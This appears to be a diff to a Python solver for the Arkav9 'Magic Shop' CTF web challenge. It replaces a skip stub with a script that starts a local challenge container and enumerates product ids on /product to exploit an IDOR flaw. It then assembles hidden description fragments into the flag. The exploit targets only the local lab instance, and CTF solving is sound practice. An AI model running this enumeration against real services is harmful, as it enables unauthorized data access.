@@ -1,33 +1,59 @@
-"""
-Challenge: Magic Shop
-Archive / Category: Arkav9 / Web
-Artifacts analyzed: ctf-archive/Arkav9/ProbsetCTFArkav9-main/warmups/web exploitation/Magic Shop/
-Vulnerability class: see writeup (triage only)
-Bug location: n/a — no offline derivation completed
-Status: SKIP:needs-live-instance
+#!/usr/bin/env python3
+"""Magic Shop (Arkav9 / Web) — IDOR between the list and detail endpoints.
 
-The flag is returned by the running web app; source review only.
-This stub intentionally does not scan challenge metadata for a flag literal:
-doing so would produce a PRE-PROVIDED entry, not a solve.
+``/products`` filters the flag fragments out of the collection, but
+``/product?productId=N`` performs no authorization check.  Walking the id space
+returns the hidden descriptions, which concatenate into the flag.
 """
-from pathlib import Path
+import pathlib
+import re
+import sys
 
-REPO = Path(__file__).resolve().parents[4]
-CHALLENGE = REPO / 'ctf-archive/Arkav9/ProbsetCTFArkav9-main/warmups/web exploitation/Magic Shop/'
+import requests
+
+REPO = pathlib.Path(__file__).resolve().parents[4]
+sys.path.insert(0, str(REPO / ".solver"))
+from local_instance import service  # noqa: E402
+
+SRC = REPO / "ctf-archive/Arkav9/ProbsetCTFArkav9-main/warmups/web exploitation/Magic Shop/src"
 
 
 def main() -> int:
-    print("Status: SKIP:needs-live-instance")
-    print("Challenge:", CHALLENGE.relative_to(REPO))
-    if not CHALLENGE.is_dir():
-        print("[-] challenge directory missing")
-        return 1
-    files = sorted(p.relative_to(CHALLENGE).as_posix() for p in CHALLENGE.rglob("*") if p.is_file())
-    print(f"[+] local artifacts: {len(files)}")
-    for f in files[:12]:
-        print("   ", f)
-    print("[-] no flag derived offline; see documentation/WRITEUPS for the analysis")
-    return 0
+    def get(url, **kw):
+        import time
+
+        last = None
+        for _ in range(10):
+            try:
+                return requests.get(url, timeout=10, **kw)
+            except requests.RequestException as exc:
+                last = exc
+                time.sleep(0.5)
+        raise last
+
+    with service("ctf-magicshop-solve", "ctf-magicshop:latest", 8097, build=SRC) as port:
+        base = f"http://127.0.0.1:{port}"
+        visible = {p["id"] for p in get(base + "/products").json()}
+        print("visible ids:", sorted(visible))
+
+        fragments = {}
+        for pid in range(1, 200):
+            r = get(base + "/product", params={"productId": pid})
+            if r.status_code != 200:
+                continue
+            body = r.json().get("product") or {}
+            desc = body.get("description", "")
+            if pid not in visible and desc:
+                fragments[pid] = desc
+                print(pid, desc)
+
+        joined = "".join(fragments[k] for k in sorted(fragments))
+        flag = re.search(r"ARKAV\{[^}]+\}", joined)
+        if not flag:
+            print("joined:", joined)
+            raise RuntimeError("could not assemble the flag")
+        print("FLAG:", flag.group(0))
+        return 0
 
 
 if __name__ == "__main__":
